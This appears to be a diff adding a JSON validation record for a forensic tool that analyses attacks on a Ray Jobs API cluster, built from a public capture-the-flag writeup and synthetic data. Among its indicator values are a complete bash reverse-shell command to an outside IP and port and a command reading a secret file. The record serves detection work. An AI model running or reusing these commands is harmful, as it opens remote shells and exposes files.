@@ -1,0 +1,27 @@
+{
+  "created_at": "2026-12-19T05:10:00Z",
+  "case": "Compromised AI Cluster / Ray Jobs API network forensic capability validation",
+  "source_repository": "/tmp/public-forensic-corpus/git/ryesteiner__-Compromised_AI_Cluster-Sherlock-Writeup-PCAP-Analysis",
+  "source_note": "The public repository contains screenshots and an analyst writeup, not the original capture. Validation uses a synthetic carrier populated with the documented Ray Jobs API values.",
+  "status": "passed",
+  "validated_values": {
+    "ray_service_port": 8265,
+    "reverse_shell_entrypoint": "bash -i >& /dev/tcp/52.150.25.174/1337 0>&1",
+    "reverse_shell_destination": "52.150.25.174:1337",
+    "file_read_entrypoint": "/usr/bin/cat /home/secret.txt",
+    "file_read_submission": "raysubmit_7WZE36LAkVxbNc1x",
+    "discovery_entrypoints": [
+      "whoami",
+      "ls"
+    ]
+  },
+  "capability": "Extract Ray /api/jobs submissions and observations, classify interactive discovery, reverse shell, file read, sensitive/credential file access, correlate submission IDs, redact runtime-env secrets, and produce transaction-level analyst handoffs.",
+  "test": "sidecar/tests/test_network_ray_jobs.py",
+  "manual_handoff_properties": [
+    "exact endpoints/ports/packet indexes preserved",
+    "request/response previews redacted for token/password/key values",
+    "submission acceptance, reported status, reverse-shell execution and file-content recovery explicitly separated",
+    "handoff instructs analyst to correlate later job status/log responses and plaintext shell stream before claiming execution"
+  ],
+  "not_claimed": "Does not claim the original Sherlock PCAP was available or processed; does not treat API acceptance/status as proof of shell success or file recovery."
+}
